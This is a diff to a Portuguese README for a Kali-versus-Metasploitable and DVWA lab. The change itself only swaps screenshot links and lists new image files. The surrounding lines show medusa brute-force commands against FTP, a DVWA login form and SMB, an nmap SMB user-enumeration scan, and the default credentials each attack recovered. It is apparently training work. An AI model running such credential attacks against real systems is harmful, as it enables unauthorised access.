@@ -32,7 +32,7 @@
 medusa -h 192.168.56.102 -U users.txt -P passes.txt -M ftp
 ```
 **Resultado:** credencial válida encontrada → `msfadmin:msfadmin`  
-**Evidência:** ![FTP](images/ConfigRedeKali.png)
+**Evidência:** ![FTP](images/ftp-sucesso.png)
 
 ### 2. DVWA (Damn Vulnerable Web App)
 ```bash
@@ -40,7 +40,7 @@ medusa -h 192.168.56.102 -U users.txt -P passes.txt -M http-form-post \
   "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:S=Welcome"
 ```
 **Resultado:** login bem-sucedido com `admin:password`  
-**Evidência:** ![DVWA](images/Medusa+Wordlist.png)
+**Evidência:** ![DVWA](images/dvwa-sucesso.png)
 
 ### 3. SMB (Samba 3.x) + Enumeração
 ```bash
@@ -48,7 +48,7 @@ nmap -p 445 --script smb-enum-users 192.168.56.102
 medusa -h 192.168.56.102 -U users.txt -P passes.txt -M smbnt
 ```
 **Resultado:** acesso SMB com `msfadmin:msfadmin`  
-**Evidência:** ![SMB](images/IP+Ping+Nmap.png)
+**Evidência:** ![SMB](images/smb-sucesso.png)
 
 ---
 
@@ -72,6 +72,9 @@ medusa -h 192.168.56.102 -U users.txt -P passes.txt -M smbnt
 ├── scripts/
 │   └── run-attacks.sh
 └── images/
+    ├── ftp-sucesso.png
+    ├── dvwa-sucesso.png
+    ├── smb-sucesso.png
     ├── ConfigRedeKali.png
     ├── ConfigRedeMeta2.png
     ├── IP+Ping+Nmap.png
